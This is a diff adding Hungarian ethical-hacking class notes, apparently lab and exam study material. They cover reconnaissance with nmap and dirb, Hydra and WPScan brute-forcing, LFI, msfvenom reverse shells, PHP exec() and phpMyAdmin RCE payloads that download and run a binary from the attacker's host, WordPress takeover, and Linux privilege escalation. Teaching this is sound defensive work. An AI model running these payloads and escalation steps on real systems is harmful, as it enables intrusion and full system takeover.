@@ -1,0 +1,193 @@
+# Etikus Hackelés – Órai Jegyzetek
+
+## 1. Linux alapok, navigáció és jogosultságok
+
+* **Útvonalak**
+  * **Abszolút hivatkozás (`/`)**: a gyökérkönyvtártól indul (pl. `/home/csanad/Documents/xd.txt`)
+  * **Relatív hivatkozás**: az aktuális mappához képest (pl. `csanad/Documents/xd.txt`)
+* **Gyorsbillentyűk és terminál**
+  * `Ctrl + L` / `clear`: képernyő tisztítása
+  * `Ctrl + C`: futó folyamat megszakítása
+  * `Ctrl + D`: kilépés a terminálból vagy a superuser munkamenetből
+  * `history`: korábbi parancsok listázása (`!sorszám`: adott sorszámú parancs újrafuttatása)
+* **Mappák és fájlok kezelése**
+  * `pwd`: aktuális könyvtár kiírása
+  * `ls`, `ls -a` (rejtett fájlok is), `ls -l` (részletes lista), `ls -d` (mappa tulajdonságai/jogosultságai)
+  * `cd <mappa>`, `cd ..` (egy szinttel feljebb), `cd` / `~` (saját könyvtár)
+  * `mkdir <mappa>`, `mkdir -p <a/b/c>` (szülőmappák automatikus létrehozása)
+  * `cat <fajl>`: fájl tartalmának kiírása
+* **Átirányítás és idézőjelek**
+  * `echo szöveg > fájl.txt`: felülírás
+  * `echo szöveg >> fájl.txt`: hozzáfűzés
+  * `echo '$(date)'`: karakterenkénti kiírás (`$(date)` marad)
+  * `echo "$(date)"`: parancs behelyettesítése és futtatása
+* **Jogosultságok (`3x3`: `u`ser, `g`roup, `o`ther)**
+  * `r` (read = 4): olvasás / mappa listázása
+  * `w` (write = 2): írás / fájl létrehozása mappában
+  * `x` (execute = 1): futtatás / mappába való belépés
+
+---
+
+## 2. Felderítés és enumeráció (Nmap, Dirb, Dirbuster, Hydra)
+
+### Nmap (port-, szolgáltatás- és oprendszer-felderítés)
+Alapértelmezetten az 1000 leggyakoribb TCP portot vizsgálja (`sudo nmap <cél>`). Gyakori portok: `20-21` FTP, `22` SSH, `23` Telnet, `25` SMTP, `53` DNS, `80` HTTP, `443` HTTPS.
+
+```bash
+# Alap scan és szolgáltatásverzió-felderítés adott tartományon
+sudo nmap -sS -sV -p 1-10000 <cél_IP>
+
+# Összes (65 535) port vizsgálata TCP SYN (stealth) scan-nel
+sudo nmap -sS -p- <cél_IP>
+
+# Egyes portok vagy tartomány
+sudo nmap -p 25,80 <cél_IP>
+sudo nmap -p 1-100 <cél_IP>
+
+# Nmap NSE scriptek futtatása (pl. sebezhetőségi scriptek)
+sudo nmap --script <script_neve> <cél_IP>
+sudo nmap --script vuln <cél_IP>
+```
+
+* **Fontos kapcsolók**
+  * `-sS`: TCP stealth scan (a 3 lépéses kézfogásból csak az eleje)
+  * `-sV`: szolgáltatás- és verziófelderítés
+  * `-O`: operációs rendszer tippelése
+  * `-sU` (UDP) és `-sn` (csak host discovery, portscan nélkül): jellemzően nem ZH-téma
+* **Nessus**: szintén sebezhetőségvizsgáló eszköz
+
+### Webes könyvtár- és fájlkeresés (`dirb` és `Dirbuster`)
+Ha a `80/tcp` (`http`) nyitva van, érdemes megnyitni böngészőben az IP-címet, megnézni a forráskódot (`Page Source`), és könyvtárakat/fájlokat keresni.
+
+```bash
+# Könyvtárkeresés wordlisttel (alapból rekurzív; -r: ne legyen rekurzív, -R: interaktív rekurzió)
+dirb http://<cél_IP> /usr/share/wordlists/dirb/common.txt
+
+# Rekurzió kikapcsolása (-r) és kiterjesztések megadása (-X)
+dirb http://<cél_IP> /usr/share/wordlists/dirb/common.txt -r -X ,.php
+```
+
+* **Dirbuster**: grafikus felületen megadható az URL és a wordlist (`/usr/share/wordlists/dirb/common.txt`). Hitelesítéshez: `Options -> Advanced Options -> Login/Auth`.
+
+### Brute-force HTTP Basic Auth ellen (`Hydra` + `dirb`)
+
+```bash
+# Jelszókeresés admin felhasználóra a /admin végponton
+hydra -l admin -P /usr/share/wordlists/rockyou.txt -s 80 <cél_IP> http-get /admin
+
+# Folytatás dirb-bel a megtalált hitelesítő adatokkal (pl. admin:princess)
+dirb http://<cél_IP>/admin /usr/share/wordlists/dirb/common.txt -r -u admin:princess -X ,.php
+```
+
+---
+
+## 3. Webes sebezhetőségek és Reverse Shell (RCE)
+
+### File Traversal / Local File Inclusion (LFI)
+* Linkek/paraméterek vizsgálatakor (pl. `filename=/etc/passwd`) érzékeny rendszerfájlok (pl. `/etc/passwd`) olvashatók ki, ha nincs megfelelő szűrés.
+
+### Reverse shell előkészítése (`msfvenom`, HTTP szerver, Netcat)
+* **Stageless vs. Staged**: Netcat (`nc`) listenerhez **stageless** payloadot érdemes használni; a *staged* payloadhoz jellemzően Meterpreter / `multi/handler` listener szükséges.
+* **Non-Meterpreter vs. Meterpreter**: `nc -lvp <port>` esetén non-Meterpreter payload használatos.
+
+```bash
+# 1. terminál: 64 bites Linux stageless reverse shell (ELF) létrehozása és kiszolgálása
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=<SAJAT_IP> LPORT=4444 -f elf > revshell
+python3 -m http.server 8000
+
+# 2. terminál: listener indítása
+nc -lvp 4444
+```
+
+Miután megérkezett a shell a listenerbe, érdemes interaktívabb PTY shellt indítani:
+
+```bash
+python3 -c 'import pty;pty.spawn("/bin/bash")'
+```
+
+### Fájlfeltöltéses / PHP `exec()` RCE minta
+Ha PHP kódot tudunk feltölteni vagy futtatni (például `exec()` segítségével), letölthetjük a payloadot a `/tmp` mappába (ahol jellemzően van írási/futtatási lehetőség), jogosultságot adhatunk rá, és futtathatjuk:
+
+```php
+<?php
+// outputs the username that owns the running php/httpd process
+// (on a system with the "whoami" executable in the path)
+exec('cd /tmp;rm -f /tmp/revshell;wget http://<SAJAT_IP>:8000/revshell;chmod 777 /tmp/revshell;/tmp/revshell', $output, $result_code);
+echo "Returned with status $result_code and output:\n";
+print_r($output);
+?>
+```
+
+---
+
+## 4. Célzott támadások: phpMyAdmin és WordPress
+
+### phpMyAdmin (pl. 4.8.1 RCE exploit `exploit-db.com`-ról)
+1. Könyvtárkereséssel (`dirb`) felderítjük a `/phpmyadmin` oldalt.
+2. Letöltjük az Exploit-DB-ről a megfelelő RCE exploitot (pl. `pma.py`), és megnézzük a használatát (`python3 pma.py`).
+3. Elindítjuk a `msfvenom` payloadot + `python3 -m http.server 8000` szervert, valamint egy külön terminálban az `nc -lvp 4444` listener-t.
+4. Futtatjuk az exploitot a cél IP-vel, porttal, útvonallal, hitelesítő adatokkal (pl. `pma` / `pmapass`) és a `/tmp`-be letöltő-futtató parancssal:
+
+```bash
+python3 pma.py <CEL_IP> 80 /phpmyadmin pma pmapass "cd /tmp;rm -f /tmp/shell.elf;wget http://<SAJAT_IP>:8000/shell.elf;chmod 777 /tmp/shell.elf;/tmp/shell.elf"
+```
+
+### WordPress támadás (`WPScan` és `Metasploit`)
+1. `nmap`-pel felderítjük a webszervert (`http://<CEL_IP>`), majd `WPScan`-nel (opcionálisan ingyenes API tokennel) felhasználókat, témákat és pluginokat enumerálunk:
+
+```bash
+sudo wpscan --url http://<CEL_IP> -e u,at,ap
+sudo wpscan --url http://<CEL_IP> -U admin -P /usr/share/wordlists/rockyou.txt
+```
+
+2. **1. módszer (Theme Editor)**: belépve a `/wp-admin` felületre (`Appearance -> Theme Editor`), szerkeszthető PHP fájlba (pl. `comments.php`) illesztjük a `php exec()` kódot, majd kiváltjuk a végrehajtását a reverse shell és a `nc` listener mellett.
+3. **2. módszer (Metasploit)**: `msfconsole` indítása után WordPress shell modul keresése (`search wordpress shell`), a kiválasztott modul beállítása (`use <szám>`, `set username ...`, `set password ...`, cél IP/port/útvonal), majd `run`.
+
+---
+
+## 5. Jogosultságnövelés (Privilege Escalation)
+
+### 1. SUID binárisok és GTFOBins összehasonlítás
+
+```bash
+find / -perm -u=s 2>/dev/null
+```
+
+* Összehasonlítjuk a találatokat egy alap/referenciagép SUID listájával, és ellenőrizzük a **GTFOBins** (`gtfobins.github.io`) oldalán, hogy az adott bináris (pl. `/usr/bin/gdb`) kihasználható-e jogosultságnövelésre (`SUID` szekció).
+
+### 2. Hash-ek kinyerése és törése `John the Ripper`-rel
+* Ha az `/etc/passwd` fájlban hash szerepel vagy írható/olvasható (`ls -l /etc/passwd`, `getfacl /etc/passwd`), kimásoljuk a sort a `felhasznalo:hash:::::` formátumban egy fájlba (pl. `bobpassword.txt`).
+* Ha a hash `$y$` formátumú, a `--format=crypt` kapcsolót is megadjuk:
+
+```bash
+sudo john bobpassword.txt -wordlist=/usr/share/wordlists/rockyou.txt
+sudo john bobpassword.txt -wordlist=/usr/share/wordlists/rockyou.txt --format=crypt
+```
+
+* Sikeres feltörés után felhasználóváltás `su <felhasznalo>` paranccsal.
+
+### 3. `sudo -l` és Python modul/script kihasználás
+
+```bash
+sudo -l
+```
+
+* Ha a jogosultságok alapján más felhasználóként (`sudo -u <user> ...`) futtatható egy Python script, és abban pl. `import random` szerepel, azonos könyvtárba létrehozott `random.py` fájllal (ahol pl. `import pty;pty.spawn("/bin/bash")` van) végrehajtható a kód a futtatáskor.
+
+### 4. `PATH` eltérítés (PATH hijacking)
+Ha egy futtatható program vagy script (pl. `./message_from_josh`) elérési út megadása nélkül hív meg egy parancsot (például `df`-et), a `PATH` változó elejére tehetünk saját futtatható fájlt:
+
+```bash
+echo 'bash' > /tmp/df
+chmod 777 /tmp/df
+export PATH=/tmp:$PATH
+```
+
+### 5. Új felhasználó felvétele az `/etc/passwd` fájlba (ha van rá írási jog)
+1. Jelszóhash generálása:
+
+```bash
+openssl passwd -5 alma
+```
+
+2. Új sor hozzáfűzése az `/etc/passwd` fájlhoz (a megfelelő UID/GID/home/shell értékekkel), majd belépés `su <uj_user>` paranccsal.
